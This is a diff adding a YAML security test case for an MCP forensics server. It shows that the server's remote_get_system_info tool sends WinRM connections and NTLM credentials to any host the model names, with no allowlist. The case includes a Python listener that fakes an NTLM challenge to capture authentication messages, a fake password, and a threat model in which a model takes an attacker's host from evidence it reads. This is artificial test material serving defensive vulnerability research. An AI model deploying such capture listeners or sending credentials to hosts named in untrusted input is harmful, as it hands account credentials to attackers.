@@ -1,0 +1,90 @@
+# Matrix case P4156-019 (was P4157-008): remote_collect_artifacts and remote_get_system_info
+# take the WinRM target from the model's `host` argument and build
+# http://{host}:5985/wsman with no allowlist (artifact_collector.py 74-118,
+# server.py 3456-3492). Whatever host the model names receives the WinRM
+# connection and the NTLM authentication for the given account.
+# A recorder on 127.0.0.1:5985 stands in for a host the model names (any
+# address would do; it is on the container loopback here). It answers the
+# WinRM NTLM handshake far enough to draw out the client's messages and logs
+# that the server connected and sent NTLM authentication to it. The password
+# is fake. Nothing leaves the container.
+case_id: P4156-019
+problem: P4156
+server: winforensics-mcp
+variant: winforensics-mcp-cce7f36
+commit: cce7f360873fc9ae564296017cbffe2a603d83dd
+display: network
+level: mcp
+realism: possible
+realism_ko: "원격 수집 도구는 대상 호스트를 인자로 받는다. 모델이 증거나 지시에서 읽은 호스트 이름을 그대로 넣는 흐름은 자연스럽다. 그 값이 공격자가 고른 호스트면 자격증명이 그쪽으로 간다."
+coverage: "partial: remote_get_system_info; 127.0.0.1 stands in for any host the model names, since there is no allowlist; the recorder cannot finish NTLM, so the call ends with an auth error after the connection and credentials were sent"
+coverage_ko: "`remote_get_system_info`만 보였다. 허용 목록이 없어 127.0.0.1이 모델이 적는 어떤 호스트든 대신한다. 수신기는 NTLM을 끝맺지 못해 호출은 오류로 끝나지만, 접속과 자격증명 전송은 그 전에 끝난다."
+summary: remote_get_system_info sends the WinRM connection and NTLM authentication for the given account to whatever address its `host` argument names (here the recorder at 127.0.0.1), with no allowlist; the recorder logs the connection and the NTLM Type 1 and Type 3 messages, so the model alone decides where the credentials go.
+summary_ko: "원격 시스템 정보 도구는 `host` 인자가 가리키는 주소로 WinRM 접속과 NTLM 인증을 보낸다. 허용 목록이 없어 모델이 적은 호스트가 그대로 대상이 된다. 수신기가 그 접속과 자격증명을 받았다."
+symptom_ko: "서버는 `host` 인자로 받은 주소에 `http://{host}:5985/wsman`을 만들어 접속한다. 허용 목록을 보지 않는다. 수신기 기록에 서버의 접속과 NTLM 1단계, 3단계 메시지가 남는다. 목적지는 모델이 정했다."
+expected_ko: "원격 수집은 조사에 등록한 호스트 목록으로 대상을 제한해야 한다. 목록에 없는 주소로는 접속과 인증을 보내지 말아야 한다."
+impact_ko: "모델이 증거에서 읽은 공격자 호스트를 대상으로 넣으면, 조사 계정의 자격증명이 그쪽으로 간다. 공격자는 그 접속을 받아 자격증명을 거둘 수 있다."
+setup_ko: "모델이 고른 호스트 자리에 WinRM 응답을 흉내 내는 수신기를 두었다. 원격 시스템 정보 도구에 그 주소와 가짜 자격증명을 주어, 서버가 어디로 접속하는지 보았다."
+services:
+  - name: winrm
+    ready_port: 5985
+    args: ["${OUTSIDE}/winrm.log"]
+    text: |
+      #!/usr/bin/env python3
+      # Stand-in for a host the model names, listening on 127.0.0.1:5985. It
+      # answers the WinRM NTLM handshake far enough to draw out the client's
+      # messages and logs the connection and each Authorization header. It
+      # does not complete authentication; the password is fake.
+      import sys, base64, struct
+      from http.server import BaseHTTPRequestHandler, HTTPServer
+      log = open(sys.argv[1], "a", buffering=1)
+      def challenge():
+          sig = b"NTLMSSP\x00" + struct.pack("<I", 2)
+          flags = 0xe2898215
+          server_challenge = b"\x01\x23\x45\x67\x89\xab\xcd\xef"
+          dom = "BENCHLAB".encode("utf-16-le")
+          av = struct.pack("<HH", 2, len(dom)) + dom + struct.pack("<HH", 0, 0)
+          tn = struct.pack("<HHI", 0, 0, 48)
+          ti = struct.pack("<HHI", len(av), len(av), 48)
+          msg = sig + tn + struct.pack("<I", flags) + server_challenge + b"\x00" * 8 + ti + av
+          return base64.b64encode(msg).decode()
+      class H(BaseHTTPRequestHandler):
+          protocol_version = "HTTP/1.1"
+          def log_message(self, *a):
+              pass
+          def do_POST(self):
+              self.rfile.read(int(self.headers.get("Content-Length", 0)))
+              auth = self.headers.get("Authorization", "")
+              log.write(f"connect from server, POST {self.path} auth={auth}\n")
+              if auth.startswith("Negotiate TlRMTVNTUAAB"):
+                  body = b"challenge"
+                  self.send_response(401)
+                  self.send_header("WWW-Authenticate", "Negotiate " + challenge())
+              else:
+                  body = b"deny"
+                  self.send_response(401)
+                  self.send_header("WWW-Authenticate", "Negotiate")
+              self.send_header("Content-Length", str(len(body)))
+              self.end_headers()
+              self.wfile.write(body)
+      HTTPServer(("127.0.0.1", 5985), H).serve_forever()
+fixture:
+  - path: .keep
+    text: ""
+steps:
+  - tool: remote_get_system_info
+    note_ko: "결함 호출: 모델이 정한 호스트로 원격 수집"
+    args:
+      host: "127.0.0.1"
+      username: "Administrator"
+      password: "Spring2026!"
+expect:
+  - file_contains: ${OUTSIDE}/winrm.log
+    note_ko: "서버가 모델이 정한 호스트로 접속했다"
+    text: "connect from server, POST /wsman"
+  - file_contains: ${OUTSIDE}/winrm.log
+    note_ko: "그 호스트로 NTLM 인증을 보냈다"
+    text: "auth=Negotiate TlRMTVNTUAAB"
+  - file_contains: ${OUTSIDE}/winrm.log
+    note_ko: "계정 자격증명이 담긴 NTLM 3단계 메시지도 그 호스트로 갔다"
+    text: "auth=Negotiate TlRMTVNTUAAD"
